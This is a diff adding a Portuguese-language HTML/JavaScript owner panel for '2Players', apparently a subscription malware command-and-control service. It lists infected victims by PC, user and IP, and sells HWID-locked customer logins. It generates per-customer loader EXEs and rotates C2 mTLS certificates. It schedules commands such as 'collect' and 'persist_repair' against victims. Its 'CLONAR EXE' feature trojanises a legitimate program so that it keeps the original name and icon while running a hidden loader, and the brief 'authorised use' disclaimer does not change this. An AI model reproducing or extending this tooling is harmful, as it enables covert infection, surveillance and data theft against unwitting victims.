@@ -1,0 +1,639 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>2Players - assinantes</title>
+<style>
+:root{color-scheme:dark}
+*{box-sizing:border-box}
+body{margin:0;padding:22px;background:#070a10;color:#e9edf5;font:13px/1.45 system-ui,"Segoe UI",Inter,sans-serif}
+h1{font-size:16px;letter-spacing:.02em;margin:0 0 4px}
+h1 span{display:block;font-size:10.5px;letter-spacing:.16em;text-transform:uppercase;color:#5d6779;margin-top:4px}
+a{color:#8ab4ff}
+button{cursor:pointer;font:inherit;border:1px solid rgba(255,255,255,.14);background:rgba(255,255,255,.05);
+  color:#e9edf5;border-radius:8px;padding:6px 11px}
+button:hover{background:rgba(255,255,255,.1)}
+button.primary{background:linear-gradient(145deg,#5865f2,#4752c4);border-color:#5865f2;font-weight:600}
+button.danger{background:linear-gradient(145deg,#b91c1c,#7f1d1d);border-color:#b91c1c}
+input,select{font:inherit;color:#e9edf5;background:#11151d;border:1px solid rgba(255,255,255,.12);
+  border-radius:8px;padding:7px 9px;outline:none}
+input:focus{border-color:#5865f2}
+.wrap{max-width:1180px;margin:0 auto}
+.card{border:1px solid rgba(255,255,255,.1);border-radius:14px;background:rgba(255,255,255,.03);padding:14px;margin:14px 0}
+.row{display:flex;gap:8px;align-items:center;flex-wrap:wrap}
+.grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:8px}
+table{width:100%;border-collapse:collapse;font-size:12.5px}
+th{text-align:left;color:#8b97ab;font-weight:600;font-size:11px;letter-spacing:.08em;text-transform:uppercase;
+  padding:8px 6px;border-bottom:1px solid rgba(255,255,255,.1)}
+td{padding:8px 6px;border-bottom:1px solid rgba(255,255,255,.05);vertical-align:top}
+code{font-family:ui-monospace,Consolas,monospace;font-size:11px;background:#0b0e14;padding:2px 6px;
+  border-radius:5px;color:#c7d2e5;word-break:break-all}
+.muted{color:#6d7b91;font-size:11.5px}
+.tag{font-size:10.5px;padding:2px 8px;border-radius:999px;border:1px solid rgba(255,255,255,.14);color:#9fb0c8}
+.tag.ok{color:#6ee7a0;border-color:rgba(110,231,160,.4)}
+.tag.err{color:#ff8b8b;border-color:rgba(255,139,139,.4)}
+#toast{position:fixed;left:50%;bottom:18px;transform:translateX(-50%);padding:9px 16px;border-radius:10px;
+  background:#141a24;border:1px solid rgba(255,255,255,.14);opacity:0;transition:opacity .18s;pointer-events:none}
+#toast.on{opacity:1}
+/* Embutido na aba Dono do painel principal: sem padding/titulo/voltar duplicados. */
+body.embed{padding:0;background:transparent}
+body.embed .wrap{max-width:none}
+body.embed h1{display:none}
+body.embed a[href="/"]{display:none}
+</style>
+</head>
+<body>
+<script>if (new URLSearchParams(location.search).get('embed') === '1') document.body.classList.add('embed');</script>
+<div class="wrap">
+ <h1>2Players - painel absoluto<span>todos os logins · todos os infectados</span></h1>
+  <div class="row" style="margin-top:10px">
+    <span class="muted">base.exe:</span> <span id="baseState" class="tag">?</span>
+    <input type="file" id="baseFile" accept=".exe" style="display:none">
+    <button id="baseBtn">subir FINALIZAD0.exe</button>
+    <div style="flex:1"></div>
+    <a href="/">voltar ao painel</a>
+  </div>
+
+  <div class="card">
+    <b>criar login do cliente</b>
+    <div class="grid" style="margin-top:10px">
+      <input id="newName" placeholder="nome do cliente">
+      <input id="newUser" placeholder="login do cliente">
+      <input id="newPass" type="password" placeholder="senha (10+ caracteres)">
+      <input id="newHwid" placeholder="HWID opcional (1 por login)">
+      <input id="newDays" type="number" value="30" min="1" placeholder="dias">
+      <button id="newLoginBtn" class="primary">Criar login</button>
+    </div>
+    <div class="row" style="margin-top:10px">
+      <button id="allowHwidBtn" class="primary">Permitir HWID</button>
+      <span class="muted">Cada login aceita no máximo 1 HWID. Sem HWID liberado, o cliente não entra.</span>
+    </div>
+    <div class="muted" style="margin-top:8px">Cada login gera o próprio EXE (botão <b>exe</b> ou <b>Gerar EXE</b> no painel do cliente) e só enxerga os alvos dele. O seu root vê todos abaixo.</div>
+  </div>
+
+  <div class="card">
+    <b>CLONAR EXE</b>
+    <div class="muted" style="margin-top:6px">O EXE gerado usa o nome e o ícone do original, abre o aplicativo original normalmente e roda o loader do login escolhido em paralelo. Use só em ambiente autorizado.</div>
+    <div class="grid" style="margin-top:10px">
+      <select id="cloneTenant"></select>
+      <input id="cloneFile" type="file" accept=".exe">
+      <button id="cloneBtn" class="primary">gerar clone</button>
+    </div>
+    <div id="cloneStatus" class="muted" style="margin-top:8px"></div>
+  </div>
+
+  <div class="card">
+    <div class="row" style="justify-content:space-between">
+      <div><b>Todos os infectados (todos os logins / todos os EXEs)</b> <span id="agentStats" class="muted"></span></div>
+      <input id="agentFilter" placeholder="filtrar login, cliente, alvo, PC, IP..." style="min-width:260px">
+    </div>
+    <table style="margin-top:10px">
+      <thead><tr>
+        <th>login</th><th>cliente</th><th>alvo</th><th>PC / usuário</th><th>IP</th><th>SO</th><th>status</th><th>último contato</th>
+      </tr></thead>
+      <tbody id="agentRows"><tr><td colspan="8" class="muted">carregando...</td></tr></tbody>
+    </table>
+  </div>
+
+  <div class="card">
+    <table>
+      <thead><tr>
+        <th>assinante</th><th>token</th><th>validade</th><th>alvos</th><th>usuarios</th><th>acoes</th>
+      </tr></thead>
+      <tbody id="rows"><tr><td colspan="6" class="muted">carregando...</td></tr></tbody>
+    </table>
+  </div>
+</div>
+<div id="toast"></div>
+
+<script>
+const $ = (id) => document.getElementById(id);
+const params = new URLSearchParams(location.search);
+const TOKEN = params.get('token') || localStorage.getItem('twoplayers_token') || '';
+const q = (p) => TOKEN ? p + (p.includes('?') ? '&' : '?') + 'token=' + encodeURIComponent(TOKEN) : p;
+
+async function api(path, method = 'GET', data = null, raw = false) {
+  const options = { method, headers: {} };
+  if (data !== null) { options.body = JSON.stringify(data); options.headers['Content-Type'] = 'application/json'; }
+  const response = await fetch(q(path), options);
+  if (raw) return response;
+  const type = response.headers.get('content-type') || '';
+  if (type.includes('json')) return response.json();
+  return { ok: response.ok, text: await response.text() };
+}
+
+function toast(text, kind = '') {
+  const el = $('toast');
+  el.textContent = text;
+  el.style.borderColor = kind === 'err' ? 'rgba(255,139,139,.5)' : kind === 'ok' ? 'rgba(110,231,160,.5)' : 'rgba(255,255,255,.14)';
+  el.classList.add('on');
+  clearTimeout(toast._t);
+  toast._t = setTimeout(() => el.classList.remove('on'), 3000);
+}
+
+function days(ms) {
+  if (!ms) return 'sem prazo';
+  const left = Math.ceil((ms - Date.now()) / 86400000);
+  return left > 0 ? left + ' dias' : 'VENCIDO';
+}
+
+function esc(value) {
+  return String(value == null ? '' : value).replace(/[&<>"']/g, (c) => ({
+    '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;',
+  }[c]));
+}
+
+let state = { tenants: [], clients: [], online: 0 };
+
+function renderAgents() {
+  const target = $('agentRows');
+  if (!target) return;
+  const filter = ($('agentFilter') && $('agentFilter').value || '').trim().toLowerCase();
+  const list = (state.clients || []).filter((c) => {
+    if (!filter) return true;
+    return [c.login, c.tenant_name, c.name, c.computer, c.user, c.ip, c.public_ip, c.os, c.ver]
+      .join(' ').toLowerCase().includes(filter);
+  });
+  if ($('agentStats')) {
+    $('agentStats').textContent = ' · ' + (state.clients || []).length + ' alvo(s) · ' + (state.online || 0) + ' online';
+  }
+  if (!list.length) {
+    target.innerHTML = '<tr><td colspan="8" class="muted">nenhum alvo encontrado</td></tr>';
+    return;
+  }
+  target.innerHTML = list.map((c) => {
+    const seen = c.last_seen ? new Date(c.last_seen).toLocaleString('pt-BR') : '';
+    const badge = c.online ? '<span class="tag ok">online</span>' : '<span class="tag">offline</span>';
+    const ip = [c.public_ip || c.ip || '', c.country_label || c.country || ''].filter(Boolean).join(' · ');
+    return '<tr>' +
+      '<td><b>' + esc(c.login || '—') + '</b></td>' +
+      '<td>' + esc(c.tenant_name || '') + '</td>' +
+      '<td><b>' + esc(c.name || '') + '</b><div class="muted">' + esc(c.id || '') + '</div></td>' +
+      '<td>' + esc(c.computer || '') + (c.user ? '<div class="muted">' + esc(c.user) + '</div>' : '') + '</td>' +
+      '<td>' + esc(ip) + '</td>' +
+      '<td>' + esc(c.os || '') + '</td>' +
+      '<td>' + badge + '</td>' +
+      '<td>' + esc(seen) + '</td>' +
+      '</tr>';
+  }).join('');
+}
+
+async function refreshAgentsOnly() {
+  const data = await api('/api/clients');
+  if (data && Array.isArray(data.clients)) {
+    state.clients = data.clients;
+    state.online = data.online || 0;
+    renderAgents();
+  }
+}
+
+async function load() {
+  const [data, clientsData] = await Promise.all([api('/api/admin/tenants'), api('/api/clients')]);
+  if (!data || !data.tenants) { $('rows').innerHTML = '<tr><td colspan="6" class="muted">sem acesso (entre como dono)</td></tr>'; return; }
+  state.tenants = data.tenants;
+  state.clients = (clientsData && Array.isArray(clientsData.clients)) ? clientsData.clients : [];
+  state.online = clientsData ? (clientsData.online || 0) : 0;
+  const me = await api('/api/me');
+  $('baseState').textContent = me && me.has_base ? 'pronta' : 'ausente';
+  $('baseState').className = 'tag ' + (me && me.has_base ? 'ok' : 'err');
+  render();
+  renderAgents();
+}
+
+function fillCloneTenants() {
+  const sel = $('cloneTenant');
+  if (!sel) return;
+  const atual = sel.value;
+  sel.innerHTML = '';
+  for (const t of (state.tenants || [])) {
+    const opt = document.createElement('option');
+    opt.value = t.id;
+    opt.textContent = (t.name || t.id) + ' · alvos ' + t.agents;
+    sel.appendChild(opt);
+  }
+  if (atual && (state.tenants || []).some((t) => t.id === atual)) sel.value = atual;
+}
+
+function cloneFileBase64(file) {
+  return new Promise((resolve, reject) => {
+    const reader = new FileReader();
+    reader.onload = () => resolve(String(reader.result || '').split(',')[1] || '');
+    reader.onerror = () => reject(new Error('falha ao ler o EXE'));
+    reader.readAsDataURL(file);
+  });
+}
+
+function render() {
+  fillCloneTenants();
+  const rows = $('rows');
+  rows.innerHTML = '';
+  if (!state.tenants.length) {
+    rows.innerHTML = '<tr><td colspan="6" class="muted">nenhum assinante ainda</td></tr>';
+    return;
+  }
+  for (const t of state.tenants) {
+    const tr = document.createElement('tr');
+    const vencido = t.expires_ms && t.expires_ms < Date.now();
+    tr.innerHTML =
+      '<td><b>' + t.name + '</b><div class="muted">' + t.id + '</div>' +
+        '<div class="muted">desde ' + t.created_at + '</div></td>' +
+      '<td><code>' + t.token + '</code></td>' +
+      '<td><span class="tag ' + (vencido ? 'err' : 'ok') + '">' + days(t.expires_ms) + '</span></td>' +
+      '<td>' + t.agents + ' / ' + t.max_agents + (t.c2_cert_revoked ? '<div><span class="tag err">mTLS revogado</span></div>' : '') + '</td>' +
+      '<td class="muted">' + (t.users.map(u => u.username + (u.hwid ? '<div><code>' + u.hwid + '</code></div>' : '<div class="muted">sem HWID</div>')).join('<br>') || 'nenhum') + '</td>' +
+      '<td></td>';
+    const actions = tr.lastElementChild;
+
+    const addUser = document.createElement('button');
+    addUser.textContent = 'usuario';
+    addUser.onclick = async () => {
+      const username = prompt('usuario do assinante ' + t.name + ':');
+      if (!username) return;
+      const password = prompt('senha (10+ caracteres):');
+      if (!password) return;
+      const hwid = prompt('HWID do PC do cliente (64 hex; pode deixar vazio e liberar depois):');
+      const res = await api('/api/admin/user', 'POST', { action: 'create', tenant: t.id, username, password, hwid: hwid || '' });
+      toast(res.ok ? 'usuario criado' : (res.error || 'falhou'), res.ok ? 'ok' : 'err');
+      load();
+    };
+
+    const bindHwid = document.createElement('button');
+    bindHwid.textContent = 'hwid';
+    bindHwid.onclick = async () => {
+      const username = prompt('usuario que vai receber o HWID:');
+      if (!username) return;
+      const target = t.users.find(u => u.username.toLowerCase() === username.toLowerCase());
+      if (!target) { toast('usuario nao encontrado', 'err'); return; }
+      const hwid = prompt('HWID liberado para ' + target.username + ' (64 hex; vazio remove):');
+      if (hwid === null) return;
+      const res = await api('/api/admin/user', 'POST', { action: 'hwid', user: target.id, hwid });
+      toast(res.ok ? 'HWID atualizado' : (res.error || 'falhou'), res.ok ? 'ok' : 'err');
+      load();
+    };
+
+    const addDays = document.createElement('button');
+    addDays.textContent = '+30d';
+    addDays.onclick = async () => {
+      const res = await api('/api/admin/tenant', 'POST', { action: 'update', tenant: t.id, days: 30, active: true });
+      toast(res.ok ? 'mais 30 dias' : 'falhou', res.ok ? 'ok' : 'err');
+      load();
+    };
+
+    const rotate = document.createElement('button');
+    rotate.textContent = 'token';
+    rotate.onclick = async () => {
+      if (!confirm('rotacionar o token de ' + t.name + '? os agentes dele param ate receberem o exe novo.')) return;
+      const res = await api('/api/admin/tenant', 'POST', { action: 'rotate', tenant: t.id });
+      if (res.ok) { await navigator.clipboard.writeText(res.token).catch(() => {}); toast('token novo copiado', 'ok'); }
+      load();
+    };
+
+    const mtls = document.createElement('button');
+    mtls.textContent = 'mtls';
+    mtls.title = 'Revogar/rotacionar o certificado mTLS deste login';
+    mtls.onclick = async () => {
+      const op = prompt('Certificado mTLS de ' + t.name + ': digite ROT para gerar novo (revoga o atual) ou REV para revogar:');
+      if (!op) return;
+      const action = op.trim().toUpperCase();
+      if (action === 'REV') {
+        if (!confirm('Revogar o certificado mTLS de ' + t.name + '? o agente para de falar ate gerar novo EXE.')) return;
+        const res = await api('/api/admin/tenant', 'POST', { action: 'revoke_cert', tenant: t.id });
+        toast(res.ok ? 'certificado mTLS revogado' : (res.error || 'falhou'), res.ok ? 'ok' : 'err');
+      } else if (action === 'ROT') {
+        if (!confirm('Rotacionar o certificado mTLS de ' + t.name + '? os loaders antigos param; gere um EXE novo.')) return;
+        const res = await api('/api/admin/tenant', 'POST', { action: 'rotate_cert', tenant: t.id });
+        toast(res.ok ? 'certificado rotacionado; gere um EXE novo' : (res.error || 'falhou'), res.ok ? 'ok' : 'err');
+      } else {
+        toast('opcao invalida', 'err');
+      }
+      load();
+    };
+
+    const build = document.createElement('button');
+    build.className = 'primary';
+    build.textContent = 'exe';
+    build.onclick = async () => {
+      toast('gerando...');
+      const response = await api('/api/build', 'POST', { tenant: t.id }, true);
+      if (!response.ok) {
+        let message = 'falhou';
+        try { message = (await response.json()).error || message; } catch {}
+        toast(message, 'err');
+        return;
+      }
+      const blob = await response.blob();
+      const a = document.createElement('a');
+      a.href = URL.createObjectURL(blob);
+      a.download = (t.name || 'cliente').replace(/[^A-Za-z0-9_-]+/g, '_') + '.exe';
+      a.click();
+      URL.revokeObjectURL(a.href);
+      toast('exe gerado (' + Math.round(blob.size / 1024) + ' KB)', 'ok');
+    };
+
+    const del = document.createElement('button');
+    del.className = 'danger';
+    del.textContent = 'remover';
+    del.onclick = async () => {
+      if (!confirm('remover o assinante ' + t.name + '? a lista dele nao some, mas o login para de funcionar.')) return;
+      await api('/api/admin/tenant', 'POST', { action: 'delete', tenant: t.id });
+      load();
+    };
+
+    const bindTotp = document.createElement('button');
+    bindTotp.textContent = '2fa';
+    bindTotp.title = 'Ativar/desativar 2FA TOTP de um usuário';
+    bindTotp.onclick = async () => {
+      const username = prompt('usuário para ativar/desativar 2FA:');
+      if (!username) return;
+      const target = t.users.find(u => u.username.toLowerCase() === username.toLowerCase());
+      if (!target) { toast('usuário não encontrado', 'err'); return; }
+      const disable = !confirm('Ativar 2FA para ' + target.username + '? OK=ativar, Cancelar=desativar');
+      const res = await api('/api/admin/user', 'POST', { action: 'totp', user: target.id, disable });
+      if (res.ok && res.uri) { prompt('Adicione esta URI no autenticador (TOTP):', res.uri); if (res.recovery_codes) prompt('CODIGOS DE RECUPERACAO (uso unico; guarde fora do painel):', res.recovery_codes.join('  ')); toast('2FA ativado', 'ok'); }
+      else if (res.ok && res.disabled) { toast('2FA desativado', 'ok'); }
+      else { toast((res && res.error) || 'falhou', 'err'); }
+    };
+    const restoreVictims = document.createElement('button');
+    restoreVictims.textContent = 'vítimas';
+    restoreVictims.title = 'Restaurar vítimas apagadas do backup deste assinante';
+    restoreVictims.onclick = async () => {
+      const res = await api('/api/victims/restore', 'POST', { tenant: t.id });
+      toast(res.ok ? 'vítimas restauradas: ' + (res.agents_restored || 0) : (res.error || 'falhou'), res.ok ? 'ok' : 'err');
+      load();
+    };
+    actions.append(addUser, bindHwid, bindTotp, restoreVictims, addDays, rotate, mtls, build, del);
+    rows.appendChild(tr);
+  }
+}
+
+$('newLoginBtn').onclick = async () => {
+  const name = $('newName').value.trim();
+  const username = $('newUser').value.trim();
+  const password = $('newPass').value;
+  const hwid = $('newHwid').value.trim();
+  const days = Number($('newDays').value) || 30;
+  if (name.length < 2) return toast('informe o nome do cliente', 'err');
+  if (username.length < 3) return toast('informe o login do cliente', 'err');
+  if (password.length < 10) return toast('a senha precisa de 10+ caracteres', 'err');
+  const res = await api('/api/admin/login', 'POST', { name, username, password, hwid, days });
+  if (res.ok) {
+    toast(hwid ? 'login criado com HWID' : 'login criado - falta liberar o HWID', 'ok');
+    $('newName').value = '';
+    $('newUser').value = '';
+    $('newPass').value = '';
+    $('newHwid').value = '';
+    load();
+  } else {
+    toast(res.error || 'falhou', 'err');
+  }
+};
+
+$('allowHwidBtn').onclick = async () => {
+  const username = prompt('Login do cliente que vai receber o HWID:');
+  if (!username) return;
+  let target = null;
+  for (const t of (state.tenants || [])) {
+    for (const u of (t.users || [])) {
+      if (u.username.toLowerCase() === username.toLowerCase()) { target = u; break; }
+    }
+    if (target) break;
+  }
+  if (!target) { toast('login nao encontrado', 'err'); return; }
+  const atual = target.hwid ? ' (atual: ' + target.hwid + ')' : '';
+  const hwid = prompt('HWID liberado para ' + target.username + atual + ' (64 hex; substitui o anterior):');
+  if (hwid === null) return;
+  if (!hwid.trim()) return toast('informe o HWID', 'err');
+  const res = await api('/api/admin/user', 'POST', { action: 'hwid', user: target.id, hwid: hwid.trim() });
+  toast(res.ok ? 'HWID liberado (1 por login)' : (res.error || 'falhou'), res.ok ? 'ok' : 'err');
+  load();
+};
+
+$('cloneBtn').onclick = async () => {
+  const tenant = $('cloneTenant').value;
+  const file = $('cloneFile').files && $('cloneFile').files[0];
+  const status = $('cloneStatus');
+  if (!tenant) { status.textContent = 'crie/selecione um login'; return; }
+  if (!file) { status.textContent = 'escolha um EXE original'; return; }
+  if (!/\.exe$/i.test(file.name)) { status.textContent = 'o arquivo precisa ser .exe'; return; }
+  if (file.size > 32 * 1024 * 1024) { status.textContent = 'EXE maior que 32 MB'; return; }
+  $('cloneBtn').disabled = true;
+  try {
+    status.textContent = 'lendo o EXE original...';
+    const original_b64 = await cloneFileBase64(file);
+    status.textContent = 'montando o clone (ícone + app + loader)...';
+    const response = await api('/api/clone', 'POST', { tenant, filename: file.name, original_b64 }, true);
+    if (!response.ok) {
+      let msg = 'falhou (' + response.status + ')';
+      try { const j = await response.json(); if (j && j.error) msg = j.error; } catch { /* ignora */ }
+      throw new Error(msg);
+    }
+    const blob = await response.blob();
+    const a = document.createElement('a');
+    a.href = URL.createObjectURL(blob);
+    a.download = file.name;
+    document.body.appendChild(a);
+    a.click();
+    a.remove();
+    URL.revokeObjectURL(a.href);
+    status.textContent = 'clone gerado: ' + file.name + ' (' + Math.round(blob.size / 1024) + ' KB)';
+    toast('clone gerado', 'ok');
+  } catch (error) {
+    status.textContent = 'erro: ' + error.message;
+    toast('clonar: ' + error.message, 'err');
+  } finally {
+    $('cloneBtn').disabled = false;
+  }
+};
+
+$('agentFilter').addEventListener('input', renderAgents);
+
+if (window.EventSource) {
+  const ownerStream = new EventSource(q('/api/stream'));
+  ownerStream.addEventListener('tick', () => { refreshAgentsOnly(); });
+} else {
+  setInterval(refreshAgentsOnly, 10000);
+}
+
+$('baseBtn').onclick = () => $('baseFile').click();
+$('baseFile').onchange = async (event) => {
+  const file = event.target.files[0];
+  if (!file) return;
+  const buffer = await file.arrayBuffer();
+  const response = await fetch(q('/api/admin/base'), { method: 'POST', body: buffer });
+  const res = await response.json().catch(() => ({ ok: false }));
+  toast(res.ok ? 'base atualizada (' + Math.round(res.bytes / 1024) + ' KB)' : (res.error || 'falhou'), res.ok ? 'ok' : 'err');
+  load();
+};
+
+load();
+</script>
+<div style="margin-top:24px">
+  <button id="btnAuditoria">ver auditoria</button>
+  <pre id="saidaAuditoria" class="muted" style="white-space:pre-wrap;margin-top:10px"></pre>
+</div>
+<script>
+  document.getElementById('btnAuditoria').addEventListener('click', async () => {
+    const alvo = document.getElementById('saidaAuditoria');
+    alvo.textContent = 'carregando...';
+    try {
+      const dados = await api('/api/admin/audit?limit=100');
+      if (!dados || !dados.entries) { alvo.textContent = 'sem acesso'; return; }
+      alvo.textContent = dados.entries.length
+        ? dados.entries.map((e) => new Date(e.created_at).toLocaleString() + '  ' +
+            (e.action || '') + '  ' + (e.tenant_id || '') + '  ' + (e.detail || '')).join('\n')
+        : 'nenhum registro';
+    } catch (erro) { alvo.textContent = 'falhou: ' + erro.message; }
+  });
+</script>
+<div style="margin-top:24px">
+  <h2 style="font-size:15px;margin-bottom:8px">Ferramentas do painel</h2>
+  <div style="display:flex;gap:8px;flex-wrap:wrap">
+    <button id="btnLog">log do painel</button>
+    <button id="btnPortable">baixar PAINEL.bat</button>
+    <button id="btnPublicUrl">definir URL publica</button>
+    <button id="btnRepack">regerar pacote</button>
+    <button id="btnExportJson">exportar JSON</button>
+    <button id="btnExportCsv">exportar CSV</button>
+    <button id="btnExportEventos">exportar eventos</button>
+    <button id="btnAgendar">agendar comando</button>
+    <button id="btnRelatorio">relatorio do dia</button>
+  </div>
+  <div id="agendaLista" style="margin-top:10px"></div>
+  <div style="display:none" id="agendaVazia"></div>
+  </div>
+  <pre id="saidaFerramentas" class="muted" style="white-space:pre-wrap;margin-top:10px;max-height:320px;overflow:auto"></pre>
+</div>
+<script>
+  (() => {
+    // Bloco isolado: as helpers do script principal nao estao no
+    // escopo, entao recriamos token, q e api aqui.
+    const TOKEN = new URLSearchParams(location.search).get('token') ||
+      localStorage.getItem('twoplayers_token') || '';
+    const q = (p) => TOKEN
+      ? p + (p.includes('?') ? '&' : '?') + 'token=' + encodeURIComponent(TOKEN)
+      : p;
+    const api = async (rota, metodo = 'GET', dados = null) => {
+      const opcoes = { method: metodo, headers: {} };
+      if (dados !== null) {
+        opcoes.body = JSON.stringify(dados);
+        opcoes.headers['Content-Type'] = 'application/json';
+      }
+      const resposta = await fetch(q(rota), opcoes);
+      const tipo = resposta.headers.get('content-type') || '';
+      if (tipo.includes('json')) return resposta.json();
+      return { ok: resposta.ok, text: await resposta.text() };
+    };
+    const alvo = document.getElementById('saidaFerramentas');
+    const escrever = (texto) => { alvo.textContent = texto; };
+
+    document.getElementById('btnLog').addEventListener('click', async () => {
+      escrever('carregando...');
+      try {
+        const texto = await fetch(q('/api/log')).then((r) => r.text());
+        escrever(texto || 'vazio');
+      } catch (erro) { escrever('falhou: ' + erro.message); }
+    });
+
+    document.getElementById('btnPortable').addEventListener('click', async () => {
+      escrever('gerando PAINEL.bat...');
+      try {
+        const resposta = await fetch(q('/api/portable'));
+        if (!resposta.ok) { escrever('falhou: ' + resposta.status); return; }
+        const blob = await resposta.blob();
+        const url = URL.createObjectURL(blob);
+        const link = document.createElement('a');
+        link.href = url;
+        link.download = 'PAINEL.bat';
+        link.click();
+        URL.revokeObjectURL(url);
+        escrever('baixado: ' + (blob.size / 1048576).toFixed(2) + ' MB');
+      } catch (erro) { escrever('falhou: ' + erro.message); }
+    });
+
+    document.getElementById('btnPublicUrl').addEventListener('click', async () => {
+      const url = prompt('URL publica (https://...):', 'https://');
+      if (url === null) return;
+      escrever('salvando...');
+      try {
+        const dados = await api('/api/public-url', 'POST', { url });
+        escrever(JSON.stringify(dados, null, 2));
+      } catch (erro) { escrever('falhou: ' + erro.message); }
+    });
+
+    const baixar = async (rota, nome) => {
+      escrever('gerando ' + nome + '...');
+      try {
+        const resposta = await fetch(q(rota));
+        if (!resposta.ok) { escrever('falhou: ' + resposta.status); return; }
+        const blob = await resposta.blob();
+        const url = URL.createObjectURL(blob);
+        const link = document.createElement('a');
+        link.href = url;
+        link.download = nome;
+        link.click();
+        URL.revokeObjectURL(url);
+        escrever('baixado: ' + nome + ' (' + (blob.size / 1024).toFixed(1) + ' KB)');
+      } catch (erro) { escrever('falhou: ' + erro.message); }
+    };
+    document.getElementById('btnExportJson').addEventListener('click', () => baixar('/api/export', 'dados.json'));
+    document.getElementById('btnExportCsv').addEventListener('click', () => baixar('/api/export?formato=csv', 'alvos.csv'));
+    document.getElementById('btnExportEventos').addEventListener('click', () => baixar('/api/export?tipo=events', 'eventos.json'));
+    document.getElementById('btnRelatorio').addEventListener('click', async () => {
+      escrever('gerando relatorio...');
+      try {
+        const texto = await fetch(q('/api/report')).then((r) => r.text());
+        escrever(texto || 'vazio');
+      } catch (erro) { escrever('falhou: ' + erro.message); }
+    });
+        const desenharAgenda = async () => {
+      const caixa = document.getElementById('agendaLista');
+      if (!caixa) return;
+      try {
+        const dados = await api('/api/admin/schedules');
+        const lista = (dados && dados.schedules) || [];
+        if (!lista.length) { caixa.innerHTML = '<div class="muted">nenhum agendamento</div>'; return; }
+        caixa.innerHTML = '<table><thead><tr><th>tipo</th><th>horario</th><th>ativo</th><th></th></tr></thead><tbody>' +
+          lista.map((a) => '<tr><td>' + a.tipo + '</td><td class="mono">' + a.horario + '</td>' +
+            '<td>' + (a.ativo ? 'sim' : 'nao') + '</td>' +
+            '<td><button class="iconbtn" data-ag-toggle="' + a.id + '">' + (a.ativo ? 'pausar' : 'ativar') + '</button> ' +
+            '<button class="iconbtn" data-ag-remove="' + a.id + '">remover</button></td></tr>').join('') +
+          '</tbody></table>';
+        caixa.querySelectorAll('[data-ag-toggle]').forEach((b) => {
+          b.onclick = async () => {
+            await api('/api/admin/schedules', 'POST', { acao: 'alternar', id: b.dataset.agToggle });
+            desenharAgenda();
+          };
+        });
+        caixa.querySelectorAll('[data-ag-remove]').forEach((b) => {
+          b.onclick = async () => {
+            await api('/api/admin/schedules', 'POST', { acao: 'remover', id: b.dataset.agRemove });
+            desenharAgenda();
+          };
+        });
+      } catch (erro) { caixa.textContent = 'falhou: ' + erro.message; }
+    };
+    document.getElementById('btnAgendar').addEventListener('click', async () => {
+      const tipo = prompt('comando a agendar (sysinfo, clean, collect, persist_repair, update):', 'sysinfo');
+      if (!tipo) return;
+      const horario = prompt('horario no formato HH:MM (ex.: 03:30):', '03:30');
+      if (!horario) return;
+      escrever('criando agendamento...');
+      try {
+        const dados = await api('/api/admin/schedules', 'POST', { acao: 'criar', tipo, horario });
+        escrever(dados && dados.ok ? 'agendado: ' + tipo + ' as ' + horario : 'falhou: ' + JSON.stringify(dados));
+        desenharAgenda();
+      } catch (erro) { escrever('falhou: ' + erro.message); }
+    });
+    desenharAgenda();
+        document.getElementById('btnRepack').addEventListener('click', async () => {
+      escrever('regenerando...');
+      try {
+        const dados = await api('/api/repack', 'POST', {});
+        escrever(JSON.stringify(dados, null, 2));
+      } catch (erro) { escrever('falhou: ' + erro.message); }
+    });
+  })();
+</script>
+</body>
+</html>
